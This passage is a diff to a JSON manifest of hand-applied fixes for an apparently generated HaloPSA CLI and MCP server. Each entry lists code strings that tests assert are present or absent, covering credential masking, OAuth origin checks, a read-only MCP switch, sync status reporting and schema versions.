-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "if msg := refuseMCPArgs(args, declared, blocked, inlineOnly, takesArgs); msg != \"\" {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/mcp_file_flags.go",
-     "contains": "func refuseMCPArgs(args map[string]any, declared, blocked, inlineOnly map[string]bool, takesArgs bool) string {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/mcp_file_flags.go",
-     "contains": "func blockedFlagsForCommand(cmd *cobra.Command) map[string]bool {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/mcp_file_flags.go",
-     "contains": "if name != mcpPositionalArgsField && !local[name] {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/mcp_file_flags.go",
-     "contains": "func flagWriteSinkNames(cmd *cobra.Command) map[string]bool {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/tools.go",
-     "contains": "return mcplib.NewToolResultError(fmt.Sprintf(\"refusing %q: it names a file on the machine running the MCP server",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/tools.go",
-     "not_contains": "multipartFileFields[binding.WireName] = fmt.Sprintf(\"%v\", v)"
     }
    ]
   },
@@ -1087,12 +1246,6 @@
    "status": "active",
    "spec_encode_followup": "Press fix: client.go.tmpl should skip the client-credentials mint when DryRun is set (the dry-run preview already uses cached material only), and auth.go.tmpl's login should honor the root --dry-run flag.",
    "asserts": [
-    {
-     "file": "cli/internal/client/client.go",
-     "contains": "if !c.DryRun && needsClientCredentialsMint(c.Config) {",
-     "min_count": 1,
-     "code_only": true
-    },
     {
      "file": "cli/internal/cli/auth.go",
      "contains": "(dry run - no request sent, nothing saved)",
@@ -1188,6 +1341,12 @@
      "contains": "func TestAuthLoginRefusesATokenRedirectToAnotherOrigin(",
      "min_count": 1,
      "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/oauth_token.go",
+     "contains": "if !oauthTokenSameHost(target.Hostname(), origin.Hostname()) {",
+     "min_count": 1,
+     "code_only": true
     }
    ]
   },
@@ -1219,7 +1378,7 @@
     },
     {
      "file": "cli/internal/client/client.go",
-     "contains": "return cliutil.FunnelWithhold(masked, held)",
+     "contains": "return cliutil.FunnelWithhold(finishCredentialMask(masked, secrets), held)",
      "min_count": 1,
      "code_only": true
     },
@@ -1231,23 +1390,17 @@
     },
     {
      "file": "cli/internal/client/client.go",
-     "contains": "Body:       c.shownErrorBody(respBody, authHeader),",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/client/client.go",
      "not_contains": "c.maskCredentialText(truncateBody(respBody), authHeader)"
     },
     {
      "file": "cli/internal/client/client.go",
-     "contains": "cliutil.SanitizeErrorBody(c.shownErrorBody(body, clientID, clientSecret))",
+     "contains": "cliutil.SanitizeErrorBody(c.shownTokenErrorBody(body, clientID, clientSecret))",
      "min_count": 1,
      "code_only": true
     },
     {
      "file": "cli/internal/client/client.go",
-     "contains": "cliutil.SanitizeErrorBody(c.shownErrorBody(body)))",
+     "contains": "cliutil.SanitizeErrorBody(c.shownTokenErrorBody(body)))",
      "min_count": 1,
      "code_only": true
     },
@@ -1350,8 +1503,42 @@
     {
      "file": "cli/internal/cli/helpers.go",
      "not_contains": "\"error\": err.Error(),"
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "bodyText := c.shownErrorBody(respBody, authHeader)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "not_contains": "bodyText := truncateBody(respBody)"
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "c.shownSummary(respBody, summary, authHeader)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "func (c *Client) shownSummary(body []byte, summary string, extraCredentials ...string) string {",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "c.holdCredentials()",
+     "min_count": 2,
+     "code_only": true
     }
-   ]
+   ],
+   "hand_wired": {
+    "mask-held": "The engine centralizes locked and unlocked masking in applyCredentialMask, which collects each raw credential.",
+    "mask-return": "Both masking paths go through the same decoded final check in applyCredentialMask.",
+    "token-exchange:internal/client/client.go:mintClientCredentials": "shownTokenErrorBody checks the whole response while the token-state lock is held.",
+    "token-exchange:internal/client/client.go:refreshAccessToken": "The same lock-aware response check runs before truncation and sanitization."
+   }
   },
   {
    "id": "chatgpt-desktop-local-web-unsupported",
@@ -1403,34 +1590,6 @@
     {
      "file": "page.json",
      "not_contains": "connects only to remote"
-    }
-   ]
-  },
-  {
-   "id": "sync-event-writer-serialized",
-   "class": "concurrent-writer",
-   "summary": "sync wraps the event writer its parallel workers share in syncSerialWriter (internal/cli/sync_event_writer.go), so two workers never call Write on it at once.",
-   "why": "The generated sync hands cmd.OutOrStdout() (or ErrOrStderr() in machine output) to every --concurrency worker, and each writes sync_start, progress and error events. os.Stdout tolerates that; the writers --deliver (a mirror into a bytes.Buffer) and --receipt-file / --audit-dir (a running SHA-256) install do not, nor does an in-process caller's buffer: Windows CI on PR #655 panicked in bytes.Buffer.grow from syncResource, and go test -race found 28 races on veeam. TestSyncWorkerPoolSerializesEventWrites pins it. A reprint regenerates sync.go and drops the wrap; tools/maintainer/replay_handfixes.py re-applies it (fleet_handfixes.json sync-event-writer-serialized).",
-   "status": "active",
-   "spec_encode_followup": "Press-side (mvanhorn/cli-printing-press#5369): the sync template should serialize the event writer its top-level worker pool shares, as its dependent path already does with lockedWriter.",
-   "asserts": [
-    {
-     "file": "cli/internal/cli/sync.go",
-     "contains": "syncEventWriter = &syncSerialWriter{w: syncEventWriter}",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/cli/sync_event_writer.go",
-     "contains": "func (s *syncSerialWriter) Write(p []byte) (int, error) {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/cli/sync_event_writer_test.go",
-     "contains": "func TestSyncWorkerPoolSerializesEventWrites(t *testing.T) {",
-     "min_count": 1,
-     "code_only": true
     }
    ]
   },
@@ -1544,13 +1703,13 @@
   },
   {
    "id": "fts-content-schema-bump-three-letter-caps",
-   "summary": "StoreSchemaVersion 7->8 and resourcesFTSContentSchemaVersion -> 8 (kept <= StoreSchemaVersion) so a store synced by the old binary rebuilds resources_fts once and WEB/SQL/DNS become searchable",
+   "summary": "Store version 14 retains the version-8 FTS content migration for existing stores. A writable open rebuilds older indexes so three-letter uppercase values become searchable.",
    "why": "Issue #464. Deleting the 3-letter ALL-CAPS drop only changes rows written from now on; resources_fts rows already on disk still lack those values. A read-write open of a store stamped below resourcesFTSContentSchemaVersion rebuilds resources_fts through the fixed filter, so the content version must sit above the old binary's stamp (7) and must not exceed StoreSchemaVersion (else the rebuild repeats on every open). The MCP server opens the store read-only, so users run `sync` once after upgrading (CHANGELOG). A reprint does NOT produce these numbers: press 4.35.5 emits StoreSchemaVersion 8 and resourcesFTSContentSchemaVersion 4, plus a v6 trigram rebuild that re-indexes stores stamped below 6. Reconcile this entry on any reprint: keep the reprint's numbers only if a store stamped 8 by this build still gets the fixed content (the trigram rebuild covers that for a stamp below 6), and never let the store version go below 8. halopsa already numbered its own parent-key purge migrations v5 to v7, so this bump to v8 continues that connector-only numbering, and resourcesFTSContentSchemaVersion is set to 8 (not 4+1=5): a store stamped 7 by the old binary passes `current < 5` as false and would never rebuild. Those numbers collide with the press's own v5 to v8 meanings; reconcile the whole halopsa migration chain by hand on a reprint. TestOpen_RebuildsFTSForThreeLetterAllCapsOnOldStore fails if either constant is wrong.",
    "status": "active",
    "asserts": [
     {
      "file": "cli/internal/store/store.go",
-     "contains": "const StoreSchemaVersion = 8",
+     "contains": "const StoreSchemaVersion = 14",
      "min_count": 1,
      "code_only": true
     },
@@ -1591,64 +1750,6 @@
     {
      "file": "cli/internal/mcp/search_desc_test.go",
      "contains": "func TestSearchToolFoundByResourceWords(t *testing.T) {",
-     "min_count": 1,
-     "code_only": true
-    }
-   ]
-  },
-  {
-   "id": "mcp-read-only-switch",
-   "class": "mcp-read-only-switch",
-   "summary": "<PREFIX>_MCP_READ_ONLY=1 lists only tools annotated readOnlyHint=true, and the code-orchestration execute tool refuses every non-GET call; the press 4.34.0 code, back-ported to a print that predates it.",
-   "why": "The connector was printed before press 4.33.4 added the switch, so it never read it: an operator who set <PREFIX>_MCP_READ_ONLY=1 still got every write tool, and <api>_execute still sent POST, PUT, PATCH and DELETE (#687 to #690). TestMCPReadOnlySwitchListsOnlyReadOnlyTools and, with code_orch.go, TestCodeOrchExecuteRefusesNonGETUnderMCPReadOnly pin it. A reprint on press 4.34.0 or later generates it and retires this entry; below that, tools/maintainer/replay_handfixes.py re-applies it (fleet_handfixes.json mcp-read-only-switch).",
-   "status": "upstreamed",
-   "spec_encode_followup": "None: press 4.34.0 generates it (cli-printing-press #4986, #5097, #5191); a reprint retires this entry.",
-   "asserts": [
-    {
-     "file": "cli/internal/cliutil/verifyenv.go",
-     "contains": "func IsMCPReadOnlyEnv() bool {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/tools.go",
-     "contains": "if cliutil.IsMCPReadOnlyEnv() {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/tools.go",
-     "contains": "func dropNonReadOnlyTools(s *server.MCPServer) {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/mcp_read_only_switch_test.go",
-     "contains": "func TestMCPReadOnlySwitchListsOnlyReadOnlyTools(t *testing.T) {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/cliutil/verifyenv.go",
-     "contains": "const MCPReadOnlyEnvVar = \"HALOPSA_MCP_READ_ONLY\"",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/code_orch.go",
-     "contains": "func codeOrchBlockedByMCPReadOnly(method string) bool {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/code_orch.go",
-     "contains": "if codeOrchBlockedByMCPReadOnly(ep.Method) {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/mcp_read_only_execute_test.go",
-     "contains": "func TestCodeOrchExecuteRefusesNonGETUnderMCPReadOnly(t *testing.T) {",
      "min_count": 1,
      "code_only": true
     }
@@ -1769,6 +1870,1219 @@
      "code_only": true
     }
    ]
+  },
+  {
+   "id": "sync-forbidden-not-partial",
+   "class": "sync-store-honesty",
+   "summary": "a resource the vendor refuses this token (HTTP 403) is recorded as skipped and no longer holds store_status at partial; a resource that errored stays partial and is named.",
+   "why": "A 403 resource never completes, so its sync_state row stayed at 0 and store_status read partial for good after a clean exit 0 (#692). store_status now says complete_with_skips only when every other resource finished, and search, sql and sync_summary name what was skipped or failed. A reprint regenerates sync.go and mcp/tools.go and drops this; tools/maintainer/replay_handfixes.py re-applies it (fleet_handfixes.json sync-forbidden-not-partial).",
+   "status": "active",
+   "spec_encode_followup": "Press-side: sync should record a resource the vendor refuses separately from one that failed (not filed yet).",
+   "asserts": [
+    {
+     "file": "cli/internal/store/sync_forbidden.go",
+     "contains": "func (s *Store) SyncCoverage() (SyncCoverage, error) {",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "resourceOutcomes := &syncOutcomes{}",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "if err := db.ClearSyncForbidden(resource); err != nil {",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "ForbiddenKey: syncForbiddenKey(w, pagesFetched, resource),",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "resourceOutcomes.note(db, res, c.DryRun)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "resourceOutcomes.summaryJSON()",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/tools.go",
+     "contains": "return mcpIncompleteStoreStatus(db, completed)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/tools.go",
+     "contains": "mcpWithSyncCoverage(db, storeStatus, ",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/store/sync_forbidden.go",
+     "contains": "func (s *Store) MarkSyncForbidden(stateKey string) error {",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/sync_coverage.go",
+     "contains": "const mcpStoreStatusCompleteWithSkips mcpStoreStatusKind = \"complete_with_skips\"",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/sync_coverage_test.go",
+     "contains": "func TestStoreStatusSeparatesForbiddenFromBroken(t *testing.T) {",
+     "min_count": 1,
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "bounded-delivery-and-uid-checks",
+   "status": "active",
+   "summary": "Pin the selected delivery directory for file operations and compare Unix file ownership without narrowing the effective UID.",
+   "why": "A reprint restores path-based temporary-file cleanup and replacement, path-based delivery state reads and narrowing UID comparisons. Use a directory handle throughout each operation and compare both UID values in a type that represents both.",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/deliver.go",
+     "contains": "root.Rename(tmp, name)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/deliver.go",
+     "contains": "root.OpenFile(tmp, os.O_WRONLY|os.O_CREATE|os.O_EXCL, 0o600)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/deliver_spacefast.go",
+     "contains": "data, err := root.ReadFile(name)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_unix.go",
+     "contains": "int64(uid) != int64(os.Geteuid())",
+     "min_count": 2,
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "nested-purchase-order-flag-names",
+   "status": "active",
+   "summary": "Map the historical CLI purchase-order options to the MCP-compatible public flag names.",
+   "why": "The original nested property paths exceed the 64-character MCP property limit. Normalize the input spec with reprint/normalize_spec.go and keep old CLI spellings on the same Cobra flags.",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/root.go",
+     "contains": "rootCmd.SetGlobalNormalizationFunc(haloLegacyFlagName)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/halo_flag_names_test.go",
+     "contains": "func TestHistoricalPurchaseOrderFlagsUseTheCurrentBindings(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "\"/Lookup\"",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "legacy-sync-resource-routes",
+   "status": "active",
+   "summary": "Preserve existing sync resource names, feed selection and default membership.",
+   "why": "Sync resource names identify persistent local rows. A press upgrade can select a different endpoint for the same name.",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "\"/Search\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "\"/IntegrationData/Get/Jamf\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "\"/IntegrationData/BigPanda/GetDeviceList\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "\"/IntegrationData/Search/DevOps\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "\"/IntegrationData/Search/Jira\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "\"/LapSafe/Get\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "\"/Lookup\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/legacy_sync_routes_test.go",
+     "contains": "func TestLegacySyncResourceRoutes(",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "halo-client-secret-post",
+   "status": "active",
+   "summary": "Send client_id and client_secret in the tenant OAuth form for login and automatic mint.",
+   "why": "The vendor specifies client_secret_post for its tenant token endpoint. The generic HTTP Basic default prevents token issuance on enforcing tenants.",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/auth.go",
+     "contains": "\"client_secret\": {clientSecret}",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "\"client_secret\": {clientSecret}",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/halo_profile_oauth_test.go",
+     "contains": "func TestHaloLoginUsesTenantForm(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/token_race_test.go",
+     "contains": "r.PostForm.Get(\"client_secret\")",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "halo-explicit-profile-verification",
+   "status": "active",
+   "summary": "Reject an explicitly selected profile without a production tenant identity adapter.",
+   "why": "MCP startup, each invocation, bound client construction and CLI setup must report that the selected tenant cannot be verified.",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/platform_client.go",
+     "contains": "func unverifiedHaloProfile(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/platform_client.go",
+     "contains": "return nil, unverifiedHaloProfile(\"\")",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/platform_client.go",
+     "contains": "return unverifiedHaloProfile(flags.clientProfileName)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/halo_profile_oauth_test.go",
+     "contains": "func TestHaloRejectsUnverifiableProfile(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/platform_cli_test.go",
+     "contains": "func TestPlatformCLIConformanceSurfaceAndGate(t *testing.T) {\n\tt.Setenv(mcpBoundProfileEnv, \"\")"
+    },
+    {
+     "file": "cli/internal/cli/halo_profile_oauth_test.go",
+     "contains": "func TestExplicitProfileIsInvocationLocal("
+    },
+    {
+     "file": "cli/internal/cli/root.go",
+     "contains": "if registeredPlatformSource == nil || strings.TrimSpace(os.Getenv(mcpBoundProfileEnv))",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/platform_client.go",
+     "contains": "func enforceMCPBoundProfile(cmd *cobra.Command, flags *rootFlags) error {\n\tif registeredPlatformSource == nil {\n\t\treturn unverifiedHaloProfile(flags.clientProfileName)",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "halo-install-read-only-compatibility",
+   "status": "active",
+   "summary": "Preserve the one-click blank default and manual read-only preset.",
+   "why": "The bundle resolver applies a new default to upgrades that never stored an explicit value. Issue 751 preserves the existing tool set for these installations.",
+   "asserts": [
+    {
+     "file": "cli/internal/mcp/halo_lapsafe_test.go",
+     "contains": "func TestInstalledHaloToolVisibility(",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "halo-lapsafe-locker-actions",
+   "status": "active",
+   "summary": "Treat locker cancellation and completion as live, confirmed actions and reserve list for the lookup.",
+   "why": "These vendor GETs change a locker transaction. Bulk sync and local reads can only use /LapSafe/Get.",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/lap-safe_list.go",
+     "contains": "path := \"/LapSafe/Get\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/lap-safe_cancel.go",
+     "contains": "!flags.yes && !flags.dryRun",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/lap-safe_complete.go",
+     "contains": "flags.dataSource == \"local\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/code_orch.go",
+     "contains": "\"lap-safe.complete\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/halo_lapsafe_test.go",
+     "contains": "func TestLapSafeMCPRespectsReadOnlyAndConfirmation(",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "halo-writable-report-field-flags",
+   "status": "active",
+   "summary": "Keep the individually addressable writable AnalyzerProfile fields on both report commands.",
+   "why": "The printer collapsed the report to one object. Scripts use the previous concrete flags, and operators can combine them with a JSON report object.",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/report_create-bookmark.go",
+     "contains": "registerHaloReportFields(cmd)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/report_create-createpdf.go",
+     "contains": "registerHaloReportFields(cmd)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/halo_report_fields.go",
+     "contains": "var haloReportFields = []haloReportField",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/halo_compat_requests_test.go",
+     "contains": "func TestReportWritableLegacyFieldsReachVendor(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/halo_flag_names.go",
+     "contains": "strings.HasPrefix(name, \"invoice-totals-\")",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/halo_report_fields.go",
+     "contains": "strconv.ParseInt(value, 10, 32)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/halo_compat_requests_test.go",
+     "contains": "var haloLegacyReportIDFlags = []string",
+     "code_only": true
+    }
+   ]
+  },
+  {
+   "id": "profile-login-storage",
+   "summary": "Keep credentials, logout, refresh and store ownership bound to the active login.",
+   "why": "A profile can share an origin with a different login. Rotating tokens and environment overrides must preserve the profile's stored identity and sidecar values.",
+   "status": "active",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/auth.go",
+     "contains": "if cfg.CredentialRouteBlocked()",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/auth.go",
+     "contains": "set-token accepts the token on stdin only",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/auth.go",
+     "contains": "cfg.CredentialSavePath()",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "c.TemplateVars = nil",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "untrusted config names base_url; credentials were not applied",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "active = c.credentials()",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "if opened.PermErr != nil",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "c.withCredentialFileLock(c.clearTokensLocked)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "!credentialsRefused && !c.LoggedOut",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "func (c *Config) SaveMintedToken(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "c.storeScopeWithRefresh(\"refresh_login_id=\"",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "if state.LoginGeneration != expected",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "if owner == scopeHash {",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "cfg.PreviousStoreScopeCredential()",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "readStoreOwner(unscoped + \".owner\")",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_envsecret_test.go",
+     "contains": "TestRepeatedTokenSavesPreserveSidecarClient",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_envsecret_test.go",
+     "contains": "TestProfileLogoutAndRefreshStayWithActiveLogin",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_perms_test.go",
+     "contains": "TestLooseConfigDropsSavedTemplateRouting",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credentials.go",
+     "contains": "root.OpenFile(name, os.O_RDONLY|NonblockingReadFlag",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_unix.go",
+     "contains": "os.O_RDONLY|unix.O_NONBLOCK",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_unix.go",
+     "contains": "fileName, syscall.O_RDONLY|unix.O_NONBLOCK",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_unix.go",
+     "contains": "return OpenedConfig{}, fmt.Errorf(\"file is not a regular file",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_windows.go",
+     "contains": "const NonblockingReadFlag = 0",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_windows.go",
+     "contains": "return OpenedConfig{}, fmt.Errorf(\"file is not a regular file",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "parseConfigData(opened.Data, cfg, path, owner)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/darwin_acl.go",
+     "contains": "err := judgeDarwinACLFile(f, activeDarwinACLReader, path, label, scope)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "if generation != start.sidecar",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "c.LoginGeneration = rand.Text()",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "global credentials belong to a different server",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "c.fileConfig.ClientID != c.ClientID || c.fileConfig.ClientSecret != c.ClientSecret",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_envsecret_test.go",
+     "contains": "TestMintLeavesReplacementLoginIntact",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/login_identity_test.go",
+     "contains": "TestOriginMismatchOmittedFromAuthStatusAndWarning",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/login_identity_test.go",
+     "contains": "TestOpaqueBearersDoNotAdoptUnknownStores",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credentials.go",
+     "contains": "LoginGeneration string",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_noconfigwrite_test.go",
+     "contains": "cryptotest.SetGlobalRandom(t, 1)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_envsecret_test.go",
+     "contains": "TestAmbientClientPairDoesNotIdentifyOpaqueBearer",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/client/client.go",
+     "contains": "login := c.Config.MintLogin()",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credentials_test.go",
+     "contains": "strings.Contains(summary, \"https://\")",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/mcp/tools_test.go",
+     "contains": "os.Stat(legacy + \".owner\")",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "c.borrowed = &borrowedLogin{source: status.Path, destination: destination",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "return withOrderedFileLocks(locks, func() error {",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "sourceLocks = []string{start.borrowed.source}",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "fresh.borrowed.source != b.source || fresh.borrowed.destination != b.destination",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "before.LoginGeneration != current.LoginGeneration",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_envsecret_test.go",
+     "contains": "TestMintRevalidatesBorrowedGlobalLogin",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config_envsecret_test.go",
+     "contains": "TestBorrowedMintWaitsForGlobalWriter",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "cliutil.ReadStoreOwnerMarker(path)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/login_identity_test.go",
+     "contains": "func TestUntrustedMarkerKeepsScopedDatabase(",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_unix.go",
+     "contains": "return verifyPrivateCredentialFile(f, path)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_unix.go",
+     "contains": "return os.OpenFile(path, os.O_RDONLY|unix.O_NONBLOCK, 0)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_windows.go",
+     "contains": "attrs.FileAttributes&windows.FILE_ATTRIBUTE_REPARSE_POINT",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/creds_perms_windows.go",
+     "contains": "return verifyWindowsHandle(f, path)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/darwin_acl_test.go",
+     "contains": "CheckDarwinPrivateFileACL(missing, \"file\")",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "cliutil.ReplaceCredentials(credsPath, persisted.credentials(), c.explicitConfig)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "cliutil.ReplaceCredentials(src.credsPath, persisted.credentials(), src.explicit)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "return false, opened.PermErr",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/config/config.go",
+     "contains": "refusing to rewrite untrusted legacy config",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
+     "contains": "verifyPrivateCredentialFile(f, path)",
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cliutil/credential_update.go",
